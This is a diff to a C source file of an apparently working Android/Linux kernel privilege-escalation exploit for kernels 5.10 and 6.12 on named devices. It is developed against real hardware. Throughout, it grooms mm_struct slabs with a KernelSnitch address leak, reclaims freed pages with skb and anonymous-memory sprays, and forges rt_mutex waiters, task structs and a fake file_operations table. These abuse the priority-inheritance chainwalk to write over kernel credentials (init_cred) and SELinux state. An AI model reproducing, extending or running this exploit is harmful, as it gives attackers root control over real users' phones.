@@ -5,11 +5,13 @@
 static struct kernelsnitch_shared_state *ks;
 static size_t mm_objs_per_slab;
 static unsigned char *skb_buf;
-static int reclaim_sv[2] = {-1, -1};
+static int reclaim_sv[RECLAIM_SOCKETS][2] = {
+    [0 ... RECLAIM_SOCKETS - 1] = {-1, -1}};
 static struct mm_ctx prepare_ctx;
 static struct mm_ctx spray_ctx;
 static struct mm_ctx pre_ctx;
 static struct mm_ctx post_ctx;
+static struct mm_ctx tail_ctx;
 static pid_t child_leak;
 
 uintptr_t page_base;
@@ -26,6 +28,7 @@ char ashmem_path[256] = "/dev/ashmem";
 
 /* 2-write support */
 int pselect_custom_write;
+volatile int pselect_last_route_signal;
 uintptr_t pselect_custom_target;
 uintptr_t pselect_custom_value;
 int pselect_child_node;  /* 1=write page+0x100 (preserves initialized), 0=write zero */
@@ -45,7 +48,12 @@ void clear_pselect_write(void) {
 void setup_kernelsnitch(void) {
   int cpu_count = (int)sysconf(_SC_NPROCESSORS_ONLN);
   ks = kernelsnitch_setup(
-      MM_STRUCT_SZ, MM_ORDER, cpu_count, KSNITCH_COLLISIONS, 0, 0);
+      MM_STRUCT_SZ, MM_ORDER, cpu_count, KSNITCH_COLLISIONS,
+      getenv("KS_VERBOSE") ? 1 : 0,
+      /* mte_enabled=0: verified on yunluo — the collision equations have a
+       * unique solution at an untagged address (0xffffff80a74fda00) on the
+       * 0x40 grid, so current->mm in the futex key carries no MTE tag. */
+      0);
 }
 
 int kernelsnitch_collisions_ready(void) {
@@ -342,13 +350,23 @@ static void fill_init_cred_copy(unsigned char *p, size_t off) {
 }
 
 void put_fake_fops_table(unsigned char *p, size_t off) {
+  int k510 = active_offsets && active_offsets->uname_r &&
+             strncmp(active_offsets->uname_r, "5.10.", 5) == 0;
   put64(p, off + FOPS_OWNER_OFF, 0);
   put64(p, off + FOPS_LLSEEK_OFF,
         fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
-  put64(p, off + FOPS_READ_OFF, 0);
-  put64(p, off + FOPS_WRITE_OFF, 0);
-  put64(p, off + FOPS_READ_ITER_OFF, text_addr(CONFIGFS_READ_ITER));
-  put64(p, off + FOPS_WRITE_ITER_OFF, text_addr(CONFIGFS_BIN_WRITE_ITER));
+  if (k510) {
+    /* 5.10 configfs bin file ops use .read/.write, not read_iter/write_iter */
+    put64(p, off + FOPS_READ_OFF, text_addr(CONFIGFS_READ_ITER));
+    put64(p, off + FOPS_WRITE_OFF, text_addr(CONFIGFS_BIN_WRITE_ITER));
+    put64(p, off + FOPS_READ_ITER_OFF, 0);
+    put64(p, off + FOPS_WRITE_ITER_OFF, 0);
+  } else {
+    put64(p, off + FOPS_READ_OFF, 0);
+    put64(p, off + FOPS_WRITE_OFF, 0);
+    put64(p, off + FOPS_READ_ITER_OFF, text_addr(CONFIGFS_READ_ITER));
+    put64(p, off + FOPS_WRITE_ITER_OFF, text_addr(CONFIGFS_BIN_WRITE_ITER));
+  }
   put64(p, off + FOPS_IOCTL_OFF, text_addr(ASHMEM_IOCTL));
   put64(p, off + FOPS_COMPAT_IOCTL_OFF, text_addr(ASHMEM_COMPAT_IOCTL));
   put64(p, off + FOPS_MMAP_OFF, text_addr(ASHMEM_MMAP));
@@ -433,10 +451,12 @@ void kill_child(pid_t child) {
 }
 
 void close_reclaim_sockets(void) {
-  for (int i = 0; i < 2; i++) {
-    if (reclaim_sv[i] >= 0) {
-      close(reclaim_sv[i]);
-      reclaim_sv[i] = -1;
+  for (int s = 0; s < RECLAIM_SOCKETS; s++) {
+    for (int i = 0; i < 2; i++) {
+      if (reclaim_sv[s][i] >= 0) {
+        close(reclaim_sv[s][i]);
+        reclaim_sv[s][i] = -1;
+      }
     }
   }
 }
@@ -463,6 +483,7 @@ void cleanup_page_prepare_state(void) {
   close_ctx_memfds(&spray_ctx);
   close_ctx_memfds(&pre_ctx);
   close_ctx_memfds(&post_ctx);
+  close_ctx_memfds(&tail_ctx);
   if (memfd_leak > 0) {
     close(memfd_leak);
     memfd_leak = -1;
@@ -471,8 +492,123 @@ void cleanup_page_prepare_state(void) {
   free_ctx_storage(&spray_ctx);
   free_ctx_storage(&pre_ctx);
   free_ctx_storage(&post_ctx);
+  free_ctx_storage(&tail_ctx);
   free(skb_buf);
   skb_buf = NULL;
+}
+
+static void slab_snapshot_line(const char *buf, const char *name, char *out,
+                               size_t outsz) {
+  char key[64];
+  snprintf(key, sizeof(key), "\n%s ", name);
+  const char *p = strstr(buf, key);
+  if (!p) {
+    snprintf(out, outsz, "%s=n/a", name);
+    return;
+  }
+  p++;
+  const char *e = strchr(p, '\n');
+  size_t l = e ? (size_t)(e - p) : strlen(p);
+  char line[256];
+  if (l >= sizeof(line)) l = sizeof(line) - 1;
+  memcpy(line, p, l);
+  line[l] = 0;
+  unsigned long act = 0, num = 0, sa = 0, sb = 0, sc = 0;
+  char *sd = strstr(line, "slabdata");
+  if (sd) sscanf(sd, "slabdata %lu %lu %lu", &sa, &sb, &sc);
+  sscanf(line, "%*s %lu %lu", &act, &num);
+  snprintf(out, outsz, "%s:%lu/%lu sl=%lu/%lu", name, act, num, sa, sb);
+}
+
+/* Diagnostic: sample /proc/slabinfo (world-readable on this device) around the
+ * base-slab release so we can see whether close(memfd_leak) actually returns
+ * the empty mm_struct slab page to the buddy allocator (mm_struct num_objs
+ * drops by 34 / slab count drops by 1) and which kmalloc cache steals it. */
+static void log_slab_snapshot(const char *tag) {
+  int fd = open("/proc/slabinfo", O_RDONLY);
+  if (fd < 0) {
+    pr_info("slab[%s] open errno=%d\n", tag, errno);
+    return;
+  }
+  static char buf[262144];
+  /* /proc/slabinfo is generated by seq_file: each read() returns at most one
+   * page, so a single read only yields the first ~4KB (entries A..F) and
+   * never reaches mm_struct. Loop until EOF. */
+  size_t off = 0;
+  while (off < sizeof(buf) - 1) {
+    ssize_t r = read(fd, buf + off, sizeof(buf) - 1 - off);
+    if (r < 0) {
+      if (errno == EINTR) continue;
+      break;
+    }
+    if (r == 0) break;
+    off += (size_t)r;
+  }
+  close(fd);
+  if (off == 0) {
+    pr_info("slab[%s] read errno=%d\n", tag, errno);
+    return;
+  }
+  buf[off] = 0;
+  char a[64], b[64], c[64], d[64], e[64];
+  slab_snapshot_line(buf, "mm_struct", a, sizeof(a));
+  slab_snapshot_line(buf, "kmalloc-4k", b, sizeof(b));
+  slab_snapshot_line(buf, "kmalloc-8k", c, sizeof(c));
+  slab_snapshot_line(buf, "kmalloc-2k", d, sizeof(d));
+  slab_snapshot_line(buf, "skbuff_head_cache", e, sizeof(e));
+  pr_info("slab[%s] %s %s %s %s %s\n", tag, a, b, c, d, e);
+}
+
+/* MOVABLE-path reclaim. If the freed base slab page sits on a
+ * MIGRATE_MOVABLE pageblock free list (pageblock type stays MOVABLE when a
+ * small-order fallback steal is not allowed to change it), the UNMOVABLE
+ * order-3 skb frag allocations can never pick it. Anonymous page faults use
+ * GFP_HIGHUSER_MOVABLE order-0 allocations: rmqueue_bulk/__rmqueue_smallest
+ * walks order 0..2 first and then splits an order-3 MOVABLE block (the low
+ * 4KB half, i.e. base itself, is returned to the faulting page; the other 7
+ * pages feed the lower lists). Filling every faulted 4KB page with the 4KB
+ * payload window skb_buf[LOCK_OFF..LOCK_OFF+4096) makes whichever page lands
+ * on the base page carry fake_lock@0, fops@0x100, fake_w0@0x300,
+ * fake_task@0x400. THP is disabled on this device ([never]), so faults are
+ * order-0. */
+static unsigned char *flood_ptr;
+static size_t flood_size;
+
+static void release_flood(void) {
+  if (flood_ptr) {
+    munmap(flood_ptr, flood_size);
+    flood_ptr = NULL;
+    flood_size = 0;
+  }
+}
+
+/* Drop the previous attempt's anonymous flood mapping. Must be called before
+ * any large fork burst (slab_drain): forking a process that still holds the
+ * 512MB flood mapping copies its ~1MB of page tables for every child, which
+ * makes 2000 slab_drain forks take minutes. */
+void release_flood_pages(void) { release_flood(); }
+
+static void flood_movable_payload(const unsigned char *buf) {
+  const char *fs = getenv("FLOOD_MB");
+  long mb = fs ? atol(fs) : 512;
+  if (mb <= 0) {
+    return;
+  }
+  size_t bytes = (size_t)mb << 20;
+  unsigned char *mem = mmap(NULL, bytes, PROT_READ | PROT_WRITE,
+                            MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+  if (mem == MAP_FAILED) {
+    pr_info("flood: mmap %ld MB failed errno=%d\n", mb, errno);
+    return;
+  }
+  unsigned char tpl[4096];
+  memcpy(tpl, buf + LOCK_OFF, sizeof(tpl));
+  for (size_t off = 0; off < bytes; off += 4096) {
+    memcpy(mem + off, tpl, sizeof(tpl));
+  }
+  flood_ptr = mem;
+  flood_size = bytes;
+  pr_info("flood: mapped and filled %ld MB at %p\n", mb, mem);
 }
 
 int clone_memfd(void) {
@@ -499,6 +635,10 @@ void prepare_ctxs(void) {
   post_ctx.mm_cnt = mm_objs_per_slab;
   post_ctx.childs = calloc(sizeof(pid_t), post_ctx.mm_cnt);
   post_ctx.memfds = calloc(sizeof(int), post_ctx.mm_cnt);
+
+  tail_ctx.mm_cnt = TAIL_PAGES * mm_objs_per_slab;
+  tail_ctx.childs = calloc(sizeof(pid_t), tail_ctx.mm_cnt);
+  tail_ctx.memfds = calloc(sizeof(int), tail_ctx.mm_cnt);
 }
 
 int prepare_skb_payload(uintptr_t base, int payload_mode) {
@@ -522,11 +662,11 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
         } else if (pselect_custom_write == 3) {
           fake_right = pselect_custom_value;
         } else if (pselect_custom_write == 2) {
-          /* Write 2 (cred): child = REAL init_cred (P0 address).
-           * child->__rb_parent_color corrupts init_cred.usage (bytes 0-7)
-           * but that's just a ref count — large value = won't be freed.
-           * uid/caps/security/user_ns all stay intact at offsets 8+. */
-          fake_right = data_addr(g_init_cred_image);
+          /* Write 2 (cred): child = REAL init_cred via the KIMAGE alias
+           * (text_addr), NOT the direct-map alias: the direct map of kernel
+           * .data can be read-only and fault on the rb_erase side-write
+           * (motogstylus2023 BUGS-FIXED Bug #1). */
+          fake_right = text_addr(g_init_cred_image);
         } else {
           /* Write 1 (selinux): child = base+0x100 → byte0=0, byte1=1 */
           fake_right = base + 0x100;
@@ -560,7 +700,19 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
   uintptr_t write_left = fake_left;
   uint64_t waiter_task = text_addr(INIT_TASK);
   uint64_t task_group = text_addr(ROOT_TASK_GROUP);
-  uint64_t pi_top_task = text_addr(INIT_TASK);
+  /* [11] rt_mutex_adjust_prio(fake_task) calls rt_mutex_setprio(fake_task,
+   * pi_task) where pi_task = top-pi-waiter(fake_task)->task. After
+   * rt_mutex_enqueue_pi(fake_task, stack_waiter) the top pi waiter is the
+   * stack waiter whose ->task is waiter word6 = select out[1] = fake_task
+   * (custom write modes). rt_mutex_setprio bails out early only if
+   * p->pi_top_task == pi_task && prio == p->prio (prio=min(120, 120)=120
+   * since fake_task->prio/normal_prio are both 120). Otherwise it calls
+   * __task_rq_lock(fake_task) which retakes the already held pi_lock and
+   * deadlocks/crashes. So pi_top_task must equal fake_task here. */
+  uint64_t pi_top_task =
+      (payload_mode == PAGE_PAYLOAD_FOPS && pselect_custom_write)
+          ? (uint64_t)fake_task
+          : text_addr(INIT_TASK);
   if (pselect_custom_write == 4) {
     /* Mode 4 fops redirect: W0's pi_tree drives the write.
      * pi_parent = fake_fops (parent for rb_set_parent)
@@ -579,6 +731,9 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     pi_top_task = SLIDE_INIT_TASK;
   }
 
+  int compact = active_offsets && active_offsets->waiter_compact;
+  uint64_t waiter_pi_tree_off =
+      compact ? 0x18ULL : (uint64_t)FAKE_WAITER_PI_TREE_ENTRY_OFF;
   for (size_t chunk = 0; chunk < SKB_SEND_SIZE; chunk += ORDER3_SIZE) {
     unsigned char *p = skb_buf + chunk + SKB_FRAG_BIAS;
 
@@ -596,20 +751,25 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     put64(p, W0_OFF + 0x00, 1);
     put64(p, W0_OFF + 0x08, 0);
     put64(p, W0_OFF + 0x10, 0);
-    put32(p, W0_OFF + FAKE_WAITER_TREE_PRIO_OFF, FAKE_WAITER_PRIO);
-    put64(p, W0_OFF + FAKE_WAITER_TREE_DEADLINE_OFF, 0);
-    put64(p, W0_OFF + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x00, write_pc);
-    put64(p, W0_OFF + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x08, write_right);
-    put64(p, W0_OFF + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x10, write_left);
-    put32(p, W0_OFF + FAKE_WAITER_PI_TREE_PRIO_OFF, FAKE_WAITER_PRIO);
-    put64(p, W0_OFF + FAKE_WAITER_PI_TREE_DEADLINE_OFF, 0);
-    int compact = active_offsets && active_offsets->waiter_compact;
     if (compact) {
+      /* 5.10 compact waiter layout: tree_entry @0x00, pi_tree_entry @0x18,
+       * task @0x30, lock @0x38, prio @0x40, deadline @0x48. */
+      put64(p, W0_OFF + 0x18, write_pc);
+      put64(p, W0_OFF + 0x20, write_right);
+      put64(p, W0_OFF + 0x28, write_left);
       put64(p, W0_OFF + 0x30, waiter_task);
       put64(p, W0_OFF + 0x38, fake_lock);
       put32(p, W0_OFF + 0x40, FAKE_WAITER_PRIO);
       put64(p, W0_OFF + 0x48, 0);
     } else {
+      /* 6.12 nested waiter: tree_prio/deadline between tree and pi_tree */
+      put32(p, W0_OFF + FAKE_WAITER_TREE_PRIO_OFF, FAKE_WAITER_PRIO);
+      put64(p, W0_OFF + FAKE_WAITER_TREE_DEADLINE_OFF, 0);
+      put64(p, W0_OFF + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x00, write_pc);
+      put64(p, W0_OFF + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x08, write_right);
+      put64(p, W0_OFF + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x10, write_left);
+      put32(p, W0_OFF + FAKE_WAITER_PI_TREE_PRIO_OFF, FAKE_WAITER_PRIO);
+      put64(p, W0_OFF + FAKE_WAITER_PI_TREE_DEADLINE_OFF, 0);
       put64(p, W0_OFF + FAKE_WAITER_TASK_OFF, waiter_task);
       put64(p, W0_OFF + FAKE_WAITER_LOCK_OFF, fake_lock);
       put32(p, W0_OFF + FAKE_WAITER_WAKE_STATE_OFF, 0);
@@ -621,15 +781,17 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     put32(p, FAKE_TASK_OFF + FAKE_TASK_NORMAL_PRIO_OFF, FAKE_TASK_PRIO);
     put32(p, FAKE_TASK_OFF + FAKE_TASK_PI_LOCK_OFF, 0);
     if (payload_mode == PAGE_PAYLOAD_FOPS) {
-      if (pselect_custom_write == 4) {
-        /* Mode 4 (fops redirect): pi_waiters points to W0's pi_tree.
-         * rt_mutex_dequeue_pi will rb_erase W0's pi_tree entry,
-         * causing rb_set_parent to write fake_fops to ASHMEM_MISC_FOPS. */
-        put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF,
-              fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
-        put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08,
-              fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
-      } else if (pselect_custom_write) {
+      if (pselect_custom_write) {
+        /* 5.10.198 chainwalk [11] does rt_mutex_dequeue_pi(fake_task, W0):
+         * rb_erase_cached(&W0->pi_tree, &fake_task->pi_waiters) is the ghost
+         * write (W0's pi_tree pc = target-8, rb_right = base+0x100), followed
+         * by rt_mutex_enqueue_pi(fake_task, stack waiter). rb_erase_cached
+         * does not clear root->rb_node (parent is target-8, not NULL), so if
+         * fake_task->pi_waiters initially pointed at W0, the enqueue would
+         * walk a stale self-referential RB_CLEAR_NODE node and rb_insert_color
+         * would spin with gparent == parent. Keeping the tree empty makes the
+         * dequeue still erase (it only uses W0's fields) and the enqueue a
+         * clean single-node insert (parent NULL -> BLACK, stops at once). */
         put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF, 0);
         put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08, 0);
       } else {
@@ -638,7 +800,7 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
       }
     } else {
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF,
-            fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
+            fake_w0 + waiter_pi_tree_off);
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08, 0);
     }
     put64(p, FAKE_TASK_OFF + FAKE_TASK_TASK_GROUP_OFF, task_group);
@@ -655,26 +817,67 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
 
     if (payload_mode == PAGE_PAYLOAD_FOPS) {
       put_fake_fops_table(p, FOPS_TABLE_OFF);
+      /* Mode 1 (SELinux): fake_right = base+0x100 = FOPS_TABLE_OFF.
+       * rb_erase follows fake_right as a child node; the fops table has
+       * kernel pointers at +8/+16 which rb_erase would treat as child
+       * nodes → crash. Overwrite the first 24 bytes with a clean leaf
+       * node (parent = W0 pi_tree, black; no children). */
+      if (pselect_custom_write == 1) {
+        uintptr_t w0_pi = fake_w0 + waiter_pi_tree_off;
+        put64(p, FOPS_TABLE_OFF + 0x00, w0_pi | 1);
+        put64(p, FOPS_TABLE_OFF + 0x08, 0);
+        put64(p, FOPS_TABLE_OFF + 0x10, 0);
+      }
       if (pselect_custom_write >= 2) {
         fill_init_cred_copy(p, CRED_COPY_OFF);
       }
     }
   }
+  /* Also put a copy of the page-relative payload layout at template offset 0.
+   * The skb1 linear head buffer is a kmalloc-4k object whose bytes 0..0xe80
+   * come from skb_buf[0..0xe80). If the freed base slab page is reused as a
+   * kmalloc-4k slab page (order-3 new_slab) before any skb frag allocation
+   * takes it, object 0 (at base+0) becomes some skb1's head buffer and now
+   * carries fake_lock@0, fops@0x100, fake_w0@0x300, fake_task@0x400. */
+  memcpy(skb_buf, skb_buf + LOCK_OFF, LOCK_OFF);
   return 1;
 }
 
 uintptr_t prepare_kernel_page(int payload_mode) {
   close_reclaim_sockets();
+  release_flood();
+  pr_info("prepare: start cleanup of previous attempt ctxs\n");
+  /* Release everything the previous attempt left behind. The kept 5/34
+   * prepare memfds and the tail fill memfds are still open; their mm_struct
+   * objects would otherwise accumulate across attempts (leak) and the old
+   * calloc'd arrays were overwritten by prepare_ctxs() without being freed. */
+  close_ctx_memfds(&prepare_ctx);
+  free_ctx_storage(&prepare_ctx);
+  close_ctx_memfds(&spray_ctx);
+  free_ctx_storage(&spray_ctx);
+  close_ctx_memfds(&pre_ctx);
+  free_ctx_storage(&pre_ctx);
+  close_ctx_memfds(&post_ctx);
+  free_ctx_storage(&post_ctx);
+  close_ctx_memfds(&tail_ctx);
+  free_ctx_storage(&tail_ctx);
+  pr_info("prepare: old ctxs released\n");
   mm_objs_per_slab = ORDER3_SIZE / MM_STRUCT_SZ;
   prepare_ctxs();
+  pr_info("prepare: ctxs allocated prep=%zu\n", prepare_ctx.mm_cnt);
 
   skb_buf = malloc(SKB_SEND_SIZE);
   memset(skb_buf, 0x41, SKB_SEND_SIZE);
+  pr_info("prepare: skb_buf allocated\n");
 
   for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
     prepare_ctx.childs[i] = clone_child();
     prepare_ctx.memfds[i] = open_memfd(prepare_ctx.childs[i]);
+    if ((i & 127) == 127) {
+      pr_info("prepare: cloned %zu/%zu\n", i + 1, prepare_ctx.mm_cnt);
+    }
   }
+  pr_info("prepare: prepare_ctx cloned\n");
 
   for (size_t i = 0; i < spray_ctx.mm_cnt; i++) {
     spray_ctx.childs[i] = clone_child();
@@ -687,7 +890,12 @@ uintptr_t prepare_kernel_page(int payload_mode) {
           cpu_count, mm_objs_per_slab, prepare_ctx.mm_cnt, spray_ctx.mm_cnt,
           pre_ctx.mm_cnt, post_ctx.mm_cnt);
   ks = kernelsnitch_setup(
-      MM_STRUCT_SZ, MM_ORDER, cpu_count, KSNITCH_COLLISIONS, 0, 0);
+      MM_STRUCT_SZ, MM_ORDER, cpu_count, KSNITCH_COLLISIONS,
+      getenv("KS_VERBOSE") ? 1 : 0,
+      /* mte_enabled=0: verified on yunluo — the collision equations have a
+       * unique solution at an untagged address (0xffffff80a74fda00) on the
+       * 0x40 grid, so current->mm in the futex key carries no MTE tag. */
+      0);
   pr_info("KernelSnitch parameters: threads=%zu collisions=%zu futexes=%zu "
           "identity_step=0x%zx\n",
           ks->thread_cnt, ks->collisions, ks->total_futexes,
@@ -700,6 +908,15 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   for (size_t i = 0; i < post_ctx.mm_cnt; i++) {
     post_ctx.childs[i] = clone_child();
   }
+  /* Tail fill: mm_struct slab pages allocated right after post_ctx so the
+   * 64KB block following the base page is occupied by live mm slab pages
+   * (prevents buddy_merge_likely() from queueing base at the free-list tail).
+   * Forked before the pre/leak/post memfds are opened; child killed right
+   * after opening its /proc/pid/mem so the object stays allocated (full slab)
+   * while inherited fd copies are dropped. */
+  for (size_t i = 0; i < tail_ctx.mm_cnt; i++) {
+    tail_ctx.childs[i] = clone_child();
+  }
 
   for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
     pre_ctx.memfds[i] = open_memfd(pre_ctx.childs[i]);
@@ -708,6 +925,9 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   for (size_t i = 0; i < post_ctx.mm_cnt; i++) {
     post_ctx.memfds[i] = open_memfd(post_ctx.childs[i]);
   }
+  for (size_t i = 0; i < tail_ctx.mm_cnt; i++) {
+    tail_ctx.memfds[i] = open_memfd(tail_ctx.childs[i]);
+  }
 
   for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
     kill_child(pre_ctx.childs[i]);
@@ -715,10 +935,15 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   for (size_t i = 0; i < post_ctx.mm_cnt; i++) {
     kill_child(post_ctx.childs[i]);
   }
+  for (size_t i = 0; i < tail_ctx.mm_cnt; i++) {
+    kill_child(tail_ctx.childs[i]);
+    tail_ctx.childs[i] = -1;
+  }
   for (size_t i = 0; i < spray_ctx.mm_cnt; i++) {
     kill_child(spray_ctx.childs[i]);
   }
   SYSCHK(waitpid(child_leak, NULL, 0));
+  log_slab_snapshot("after-alloc");
 
   int collisions_found = (int)kernelsnitch_found_collisions(ks);
   pr_info("KernelSnitch collisions: %s\n",
@@ -761,12 +986,14 @@ uintptr_t prepare_kernel_page(int payload_mode) {
     return 0;
   }
 
-  SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, reclaim_sv));
-  int sndbuf = 1 << 20;
-  setsockopt(reclaim_sv[0], SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
-  int reclaim_flags = fcntl(reclaim_sv[0], F_GETFL, 0);
-  if (reclaim_flags >= 0) {
-    fcntl(reclaim_sv[0], F_SETFL, reclaim_flags | O_NONBLOCK);
+  int sndbuf = 8 << 20;
+  for (int s = 0; s < RECLAIM_SOCKETS; s++) {
+    SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, reclaim_sv[s]));
+    setsockopt(reclaim_sv[s][0], SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
+    int reclaim_flags = fcntl(reclaim_sv[s][0], F_GETFL, 0);
+    if (reclaim_flags >= 0) {
+      fcntl(reclaim_sv[s][0], F_SETFL, reclaim_flags | O_NONBLOCK);
+    }
   }
   int pcp_shaping_sv[2];
   SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, pcp_shaping_sv));
@@ -807,23 +1034,94 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   sched_yield();
   sched_yield();
   sched_yield();
-  SYSCHK(close(memfd_leak));
-  memfd_leak = -1;
-  for (int i = 0; i < SKB_RECLAIM_SENDS; i++) {
-    errno = 0;
-    ssize_t sent = sendmsg(reclaim_sv[0], &msg, MSG_DONTWAIT);
-    if (sent <= 0) {
-      break;
+  pr_info("heapspray: closing pre/post/spray memfds done\n");
+  /* SLUB only discards an empty slab back to the buddy allocator when the
+   * node partial list already holds >= s->min_partial (5) slabs; otherwise
+   * the empty base slab stays parked on mm_cachep's partial list and the
+   * reclaim skb sends can never take it. Free most prepare_ctx mm objects
+   * (each page keeps its last 5 objects alive) so the prepare slabs are
+   * unfrozen into the node partial list (>= 5 partial slabs) before
+   * close(memfd_leak) frees the last object on the base slab (child_leak). */
+  pr_info("heapspray: prepare release start cnt=%zu\n", prepare_ctx.mm_cnt);
+  for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
+    if ((i % mm_objs_per_slab) < (mm_objs_per_slab - 5)) {
+      SYSCHK(close(prepare_ctx.memfds[i]));
+      prepare_ctx.memfds[i] = -1;
+    }
+    /* Always kill the child, even for the kept 5/34 objects: each forked
+     * child inherits copies of all previously opened memfds, so a surviving
+     * child (e.g. kept child i > j) keeps memfds[j] referenced and prevents
+     * mm_struct j from ever being freed. Killing every child drops those
+     * inherited copies; only the parent's fd for the kept 5/34 objects stays
+     * open, so exactly those objects remain in use (5 per slab page). */
+    kill_child(prepare_ctx.childs[i]);
+    prepare_ctx.childs[i] = -1;
+    if ((i & 63) == 63) {
+      pr_info("heapspray: prepare release i=%zu\n", i);
     }
   }
+  pr_info("heapspray: partial prepare release done, closing memfd_leak\n");
+  log_slab_snapshot("before-leak-close");
+  /* Pre-warm kmalloc-4k (skb linear head) and skbuff_head_cache by sending
+   * and draining SKB_WARMUP_SEGS segments BEFORE the base page is released.
+   * kmalloc-4k slabs are order-3: if the reclaim send had to allocate a new
+   * kmalloc-4k slab page it would compete with our order-3 frag allocation
+   * for the freshly discarded base page. Use a static buffer so no user
+   * mmap/brk page faults disturb the buddy state here. */
+  static unsigned char warmup_drain_buf[65536];
+  {
+    size_t total_got = 0;
+    for (int s = 0; s < RECLAIM_SOCKETS; s++) {
+      size_t sent_bytes = 0;
+      for (int i = 0; i < SKB_WARMUP_SEGS; i++) {
+        errno = 0;
+        ssize_t sent = sendmsg(reclaim_sv[s][0], &msg, MSG_DONTWAIT);
+        if (sent <= 0) {
+          if (s == 0) {
+            pr_info("heapspray: warmup sock%d send #%d ret=%zd errno=%d\n",
+                    s, i, sent, errno);
+          }
+          break;
+        }
+        sent_bytes += (size_t)sent;
+      }
+      size_t got = 0;
+      while (got < sent_bytes) {
+        ssize_t n = recv(reclaim_sv[s][1], warmup_drain_buf, 65536, 0);
+        if (n <= 0) break;
+        got += (size_t)n;
+      }
+      total_got += got;
+    }
+    pr_info("heapspray: warmup drained %zu bytes\n", total_got);
+  }
+  log_slab_snapshot("after-warmup");
+  SYSCHK(close(memfd_leak));
+  memfd_leak = -1;
+  pr_info("heapspray: memfd_leak closed, sending reclaim skbs\n");
+  int sent_ok = 0, sent_fail = 0;
+  for (int s = 0; s < RECLAIM_SOCKETS; s++) {
+    for (int i = 0; i < SKB_RECLAIM_SENDS; i++) {
+      errno = 0;
+      ssize_t sent = sendmsg(reclaim_sv[s][0], &msg, MSG_DONTWAIT);
+      if (sent <= 0) {
+        if (sent_fail < 8) {
+          pr_info("heapspray: reclaim sock%d send #%d ret=%zd errno=%d\n",
+                  s, i, sent, errno);
+        }
+        sent_fail++;
+        break;
+      }
+      sent_ok++;
+    }
+  }
+  pr_info("heapspray: reclaim sends ok=%d fail=%d\n", sent_ok, sent_fail);
+  flood_movable_payload(skb_buf);
+  pr_info("heapspray: reclaim sends done, ks cleanup\n");
+  log_slab_snapshot("after-sends");
   kernelsnitch_cleanup(ks);
   ks = NULL;
-
-  for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-    SYSCHK(close(prepare_ctx.memfds[i]));
-    prepare_ctx.memfds[i] = -1;
-    kill_child(prepare_ctx.childs[i]);
-  }
+  pr_info("heapspray: ks cleanup done\n");
 
   return base;
 }
@@ -864,6 +1162,10 @@ ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t l
   errno = 0;
   int set_ret = try_set_ashmem_name_blob(fd, blob, sizeof(blob));
   int set_errno = errno;
+  if (getenv("CFGDBG")) {
+    pr_info("cfgdbg fd=%d target=%016llx set_ret=%d set_errno=%d\n",
+            fd, (unsigned long long)target, set_ret, set_errno);
+  }
   if (set_ret != 0) {
     errno = set_errno;
     return -1;
@@ -871,6 +1173,9 @@ ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t l
 
   errno = 0;
   ssize_t wr = pwrite(fd, data, len, 0);
+  if (getenv("CFGDBG")) {
+    pr_info("cfgdbg pwrite fd=%d len=%zu ret=%zd errno=%d\n", fd, len, wr, errno);
+  }
   return wr;
 }
 
@@ -958,4 +1263,58 @@ unsigned long env_ulong(const char *name, unsigned long def) {
   char *v = getenv(name);
   if (!v) return def;
   return strtoul(v, NULL, 0);
+}
+
+/* Diagnostic: read back the skb data pages (reclaim socket) after the route
+ * to see which chainwalk steps touched the payload page.
+ * Layout of skb_buf (64 KB, same in both 32 KB chunks):
+ *   0x0e80 fake rt_mutex, 0x0f80 fake fops, 0x1180 W0, 0x1280 fake_task. */
+void dump_ghostlock_payload(const char *tag) {
+  if (!skb_buf) {
+    pr_info("PAYDUMP(%s): skb_buf invalid\n", tag);
+    return;
+  }
+  static unsigned char buf[65536];
+  int nonzero = 0, short_reads = 0, recv_msgs = 0;
+  for (int s = 0; s < RECLAIM_SOCKETS; s++) {
+    if (reclaim_sv[s][1] < 0) continue;
+    int fl = fcntl(reclaim_sv[s][1], F_GETFL, 0);
+    if (fl >= 0) fcntl(reclaim_sv[s][1], F_SETFL, fl | O_NONBLOCK);
